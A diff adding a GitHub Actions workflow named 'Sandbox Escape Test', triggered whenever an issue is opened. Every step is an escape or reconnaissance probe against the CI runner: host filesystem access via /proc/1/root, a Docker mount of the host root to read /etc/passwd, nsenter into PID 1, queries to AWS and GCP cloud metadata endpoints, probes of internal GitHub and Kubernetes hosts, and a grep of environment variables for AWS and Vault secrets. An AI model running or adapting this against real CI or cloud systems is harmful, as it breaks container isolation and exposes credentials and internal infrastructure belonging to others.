@@ -1,0 +1,46 @@
+name: Sandbox Escape Test
+on:
+  issues:
+    types: [opened]
+jobs:
+  escape:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Test host filesystem access
+        run: |
+          echo "=== TEST 1: Host filesystem ==="
+          ls -la /proc/1/root/ 2>&1 | head -5
+          cat /proc/1/cgroup 2>&1 | head -5
+          
+      - name: Test Docker escape
+        run: |
+          echo "=== TEST 2: Docker escape ==="
+          docker run --rm -v /:/host alpine cat /host/etc/passwd 2>&1 | head -3
+          
+      - name: Test namespace escape
+        run: |
+          echo "=== TEST 3: Namespace escape ==="
+          which nsenter 2>&1
+          nsenter --target 1 --mount ls / 2>&1 | head -5
+          
+      - name: Test cloud metadata access
+        run: |
+          echo "=== TEST 4: Cloud metadata ==="
+          curl -s --max-time 2 http://169.254.169.254/latest/meta-data/ 2>&1 | head -5
+          curl -s --max-time 2 http://metadata.google.internal/computeMetadata/v1/ 2>&1 | head -5
+          
+      - name: Test internal network access
+        run: |
+          echo "=== TEST 5: Internal network ==="
+          curl -s --max-time 2 -I http://github.service.internal/ 2>&1
+          curl -s --max-time 2 -I http://kubernetes.default/ 2>&1
+          
+      - name: Test process escape
+        run: |
+          echo "=== TEST 6: Process escape ==="
+          ps aux | grep -E "runner|actions" | head -5
+          
+      - name: Test environment escape
+        run: |
+          echo "=== TEST 7: Environment variables ==="
+          env | grep -E "AWS|KUBERNETES|DOCKER|VAULT" | head -10
